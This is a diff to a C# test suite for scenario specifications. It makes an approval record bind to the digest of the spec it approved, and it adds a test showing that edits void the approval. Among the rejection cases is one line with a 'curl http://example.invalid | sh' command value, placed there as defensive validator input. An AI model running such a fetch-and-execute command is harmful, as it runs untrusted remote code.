@@ -78,7 +78,6 @@ public class EngineeringApplicationFactsTests
             n => n["timeoutSeconds"] = 31,
             n => n["kind"] = AppKind.Api,
             n => n["resources"] = new JsonArray("booking-store"),
-            n => n["authority"] = new JsonObject { ["role"] = AppAuthorityRole.Owner, ["approval"] = "approval-1" },
         };
 
         var seen = new HashSet<string> { FactFixtures.Spec().Digest };
@@ -103,7 +102,7 @@ public class EngineeringApplicationFactsTests
         // The resources are a set: in what order they are named changes nothing.
         Assert.Equal(pinned.Digest, (pinned with { Resources = ["loopback-port", "booking-store"] }).Digest);
         // A writer is nobody who can approve what its own work is held to.
-        Assert.NotNull((pinned with { Authority = new("writer", "approval-2") }).Problem);
+        Assert.NotNull((pinned with { Authority = new("writer", "approval-2", pinned.Digest) }).Problem);
         // Any one of them missing, and it isn't pinned.
         Assert.False((pinned with { DriverVersion = null }).Pinned);
         Assert.False((pinned with { ProfileVersion = null }).Pinned);
@@ -136,7 +135,7 @@ public class EngineeringApplicationFactsTests
             (n => n["driver"] = "", FactProblem.Invalid),
             (n => n["steps"]![0]!["expect"] = "409", FactProblem.Invalid),
             (n => n["steps"]![0]!["path"] = new string('a', 5000), FactProblem.Invalid),               // more than a scenario holds
-            (n => n["authority"] = new JsonObject { ["role"] = "writer", ["approval"] = "approval-1" }, FactProblem.Invalid),
+            (n => n["authority"] = new JsonObject { ["role"] = "writer", ["approval"] = "approval-1", ["digest"] = "sha256:" + new string('0', 64) }, FactProblem.Invalid),
             (n => n["resources"] = new JsonArray("booking-store", "booking-store"), FactProblem.Invalid),
             (n => n["judge"] = "candidate", FactProblem.Unknown),                                      // the scenario doesn't choose who judges it
             (n => n["command"] = "curl http://example.invalid | sh", FactProblem.Unknown),
@@ -379,5 +378,31 @@ public class EngineeringApplicationFactsTests
             Assert.NotNull((spec with { Steps = [spec.Steps[0] with { Arguments = text }, spec.Steps[1]] }).Problem);
             Assert.NotNull((spec with { Steps = [spec.Steps[0] with { Expect = text }, spec.Steps[1]] }).Problem);
         }
+    }
+
+
+    [Fact]
+    public void Who_approved_a_scenario_is_no_part_of_what_was_approved()
+    {
+        var pinned = FactFixtures.Spec(FactFixtures.PinnedSpec);
+        Assert.Equal(pinned.Digest, pinned.Authority!.Digest);
+
+        // Approved again, by someone else, under another id: the same scenario, and evidence of it still is.
+        var again = pinned.Approve(AppAuthorityRole.TestDesigner, "approval-7");
+        Assert.Null(again.Problem);
+        Assert.Equal(pinned.Digest, again.Digest);
+        Assert.Equal(FactFixtures.Evidence().Spec, again.Digest);
+        Assert.Equal(pinned.Digest, (pinned with { Authority = null }).Digest);
+        Assert.Equal(pinned.Digest, FactFixtures.Whole(AppSpec.Read(again.ToJson().ToJsonString())).Digest);
+
+        // Anything changed in what was approved, and the approval kept with it is of something else: it is refused, not carried over.
+        var changed = pinned with { TimeoutSeconds = 31 };
+        Assert.NotEqual(pinned.Digest, changed.Digest);
+        Assert.NotNull(changed.Problem);
+        var node = FactFixtures.Node(FactFixtures.PinnedSpec);
+        node["steps"]![0]!["expect"]!["status"] = 200;
+        Assert.Equal(FactProblem.Invalid, FactFixtures.RefusedFor(AppSpec.Read(node.ToJsonString())));
+        // Approved as it now is, it is whole again, and another scenario.
+        Assert.Null(changed.Approve(AppAuthorityRole.Owner, "approval-8").Problem);
     }
 }
